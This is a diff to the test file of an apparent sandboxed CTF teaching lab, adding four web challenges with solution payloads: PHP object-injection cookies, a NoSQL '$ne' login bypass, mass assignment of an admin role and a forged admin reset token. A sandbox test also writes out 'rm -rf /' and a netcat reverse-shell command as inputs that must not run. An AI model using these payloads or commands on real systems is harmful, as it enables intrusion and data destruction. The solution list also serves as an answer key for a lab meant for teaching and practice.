@@ -7,6 +7,8 @@
 3. flag 判分严格，答错不泄露答案。
 """
 
+import base64
+import json
 import os
 import sys
 from urllib.parse import quote
@@ -46,6 +48,12 @@ MULTIPART = (
     "PNG\r\n"
     "------lab--\r\n"
 )
+
+# 反序列化关的标准 payload：Diag 是带危险魔术方法的类，cmd 走玩具 shell
+OBJ_PAYLOAD = 'O:4:"Diag":1:{s:3:"cmd";s:19:"cat secret/flag.txt";}'
+OBJ_COOKIE = base64.b64encode(OBJ_PAYLOAD.encode()).decode()
+
+ADMIN_RESET_TOKEN = base64.b64encode(b"admin:lab-2026").decode()
 
 # (关卡 id, method, path, headers, body, 是否需要二次请求)
 SOLUTIONS = [
@@ -127,6 +135,38 @@ SOLUTIONS = [
         '"file:///secret/flag.txt">]><data><user>&xxe;</user></data>',
         False,
     ),
+    (
+        "php-object-inject",
+        "GET",
+        "/preferences",
+        {"Cookie": "profile=" + OBJ_COOKIE},
+        "",
+        False,
+    ),
+    (
+        "nosql-inject",
+        "POST",
+        "/api/v2/login",
+        {"Content-Type": "application/json"},
+        '{"username":{"$ne":null},"password":{"$ne":null}}',
+        False,
+    ),
+    (
+        "mass-assignment",
+        "PATCH",
+        "/api/users/me",
+        {"Content-Type": "application/json"},
+        '{"nickname":"小林","role":"admin"}',
+        False,
+    ),
+    (
+        "reset-token",
+        "POST",
+        "/reset-password",
+        {"Content-Type": "application/x-www-form-urlencoded"},
+        "token=" + ADMIN_RESET_TOKEN + "&new_password=hacked123",
+        False,
+    ),
 ]
 
 
@@ -135,8 +175,8 @@ SOLUTIONS = [
 
 def test_challenge_count_and_unique_ids():
     ids = [c.id for c in CHALLENGES]
-    assert len(ids) == 14
-    assert len(set(ids)) == 14
+    assert len(ids) == 18
+    assert len(set(ids)) == 18
 
 
 def test_every_challenge_has_teaching_fields():
@@ -322,6 +362,175 @@ def test_ssrf_only_reaches_virtual_internal():
     assert "内网运维面板" in internal.body
 
 
+# ---------------------------------------------------------------- 反序列化关
+
+
+def _diag_cookie(cmd: str) -> dict:
+    payload = f'O:4:"Diag":1:{{s:3:"cmd";s:{len(cmd)}:"{cmd}";}}'
+    return {"Cookie": "profile=" + base64.b64encode(payload.encode()).decode()}
+
+
+def test_deserialization_requires_base64_cookie():
+    """直接把明文 payload 塞进 Cookie 应该被拒，逼玩家真的做一次编码。"""
+    response = dispatch(
+        "php-object-inject",
+        method="GET",
+        path="/preferences",
+        headers={"Cookie": "profile=" + OBJ_PAYLOAD},
+    )
+    assert response.status == 400
+    assert get_challenge("php-object-inject").flag not in response.body
+
+
+def test_deserialization_reports_string_length_mismatch():
+    """s:N 里的 N 写错要给出可读报错——这是该关的教学点之一。"""
+    payload = 'O:4:"Diag":1:{s:3:"cmd";s:5:"whoami";}'
+    response = dispatch(
+        "php-object-inject",
+        method="GET",
+        path="/preferences",
+        headers={"Cookie": "profile=" + base64.b64encode(payload.encode()).decode()},
+    )
+    assert response.status == 400
+    assert "长度" in response.body
+
+
+def test_deserialization_source_leak_does_not_contain_flag():
+    response = dispatch("php-object-inject", method="GET", path="/src/Profile.php")
+    assert response.status == 200
+    assert "Diag" in response.body and "__wakeup" in response.body
+    assert get_challenge("php-object-inject").flag not in response.body
+
+
+def test_deserialization_gadget_stays_inside_sandbox():
+    """gadget 里写危险命令只能是「command not found」，不能真执行。"""
+    for cmd in ("rm -rf /", "nc -e /bin/sh 1.2.3.4 4444"):
+        response = dispatch(
+            "php-object-inject", method="GET", path="/preferences", headers=_diag_cookie(cmd)
+        )
+        assert "command not found" in response.body, cmd
+
+
+def test_deserialization_unknown_class_errors_out():
+    payload = 'O:7:"Unknown":0:{}'
+    response = dispatch(
+        "php-object-inject",
+        method="GET",
+        path="/preferences",
+        headers={"Cookie": "profile=" + base64.b64encode(payload.encode()).decode()},
+    )
+    assert response.status == 500
+    assert "找不到类" in response.body
+
+
+# ---------------------------------------------------------------- NoSQL 注入关
+
+
+def test_nosql_string_credentials_still_rejected():
+    response = dispatch(
+        "nosql-inject",
+        method="POST",
+        path="/api/v2/login",
+        headers={"Content-Type": "application/json"},
+        body='{"username":"admin","password":"wrong-password"}',
+    )
+    assert response.status == 401
+    assert get_challenge("nosql-inject").flag not in response.body
+
+
+def test_nosql_regex_operator_also_bypasses():
+    response = dispatch(
+        "nosql-inject",
+        method="POST",
+        path="/api/v2/login",
+        headers={"Content-Type": "application/json"},
+        body='{"username":"admin","password":{"$regex":".*"}}',
+    )
+    assert response.status == 200
+    assert get_challenge("nosql-inject").flag in response.body
+
+
+def test_nosql_rejects_non_json_body():
+    response = dispatch(
+        "nosql-inject",
+        method="POST",
+        path="/api/v2/login",
+        headers={"Content-Type": "application/json"},
+        body="username=admin&password=x",
+    )
+    assert response.status == 400
+
+
+# ---------------------------------------------------------------- 批量赋值关
+
+
+def test_mass_assignment_keeps_identity_fields():
+    response = dispatch(
+        "mass-assignment",
+        method="PATCH",
+        path="/api/users/me",
+        headers={"Content-Type": "application/json"},
+        body='{"id":999,"username":"root","nickname":"x","role":"admin"}',
+    )
+    user = json.loads(response.body)["user"]
+    assert user["id"] == 1001
+    assert user["username"] == "lin"
+    assert user["role"] == "admin"
+
+
+def test_mass_assignment_without_role_does_not_leak():
+    response = dispatch(
+        "mass-assignment",
+        method="PATCH",
+        path="/api/users/me",
+        headers={"Content-Type": "application/json"},
+        body='{"nickname":"小明"}',
+    )
+    assert "admin_console_note" not in response.body
+
+
+# ---------------------------------------------------------------- 重置令牌关
+
+
+def test_reset_token_cannot_be_requested_for_admin():
+    response = dispatch("reset-token", method="GET", path="/forgot-password?user=admin")
+    assert response.status == 403
+    assert get_challenge("reset-token").flag not in response.body
+
+
+def test_reset_token_rejects_garbage():
+    response = dispatch(
+        "reset-token",
+        method="POST",
+        path="/reset-password",
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+        body="token=YWJj&new_password=hacked123",
+    )
+    assert response.status == 403
+
+
+def test_reset_token_for_other_user_does_not_leak():
+    token = base64.b64encode(b"alice:lab-2026").decode()
+    response = dispatch(
+        "reset-token",
+        method="POST",
+        path="/reset-password",
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+        body=f"token={token}&new_password=hacked123",
+    )
+    assert response.status == 200
+    assert get_challenge("reset-token").flag not in response.body
+
+
+def test_reset_token_is_predictable_by_design():
+    """这一关的漏洞就是「令牌可预测」，测试直接把规律钉住。"""
+    from app.ctf.handlers_misc import _token_for, _user_from_token
+
+    assert _token_for("alice") != _token_for("admin")
+    assert _user_from_token(_token_for("admin")) == "admin"
+    assert base64.b64decode(ADMIN_RESET_TOKEN).decode() == "admin:lab-2026"
+
+
 # ---------------------------------------------------------------- 状态与边界
 
 
@@ -431,8 +640,8 @@ def test_api_challenges_and_send():
     listing = client.get("/api/ctf/challenges", headers=headers)
     assert listing.status_code == 200
     body = listing.json()["data"]
-    assert len(body["challenges"]) == 14
-    assert body["stats"]["total"] == 14
+    assert len(body["challenges"]) == 18
+    assert body["stats"]["total"] == 18
 
     sent = client.post(
         "/api/ctf/send",
@@ -477,7 +686,7 @@ def test_api_submit_and_progress():
     assert progress.status_code == 200
     data = progress.json()["data"]
     assert "logic-price" in data["solved"]
-    assert data["total"] == 14
+    assert data["total"] == 18
 
 
 def test_api_hints_endpoint():
@@ -528,7 +737,7 @@ def test_ctf_endpoints_have_their_own_rate_limit():
 
 
 def test_ctf_rate_limit_allows_a_solving_session():
-    """连续打 14 关（每关至少 2 个请求）不该被限流。"""
+    """连续打 18 关（每关至少 2 个请求）不该被限流。"""
     import asyncio
 
     from app.core.rate_limiter import RateLimiter
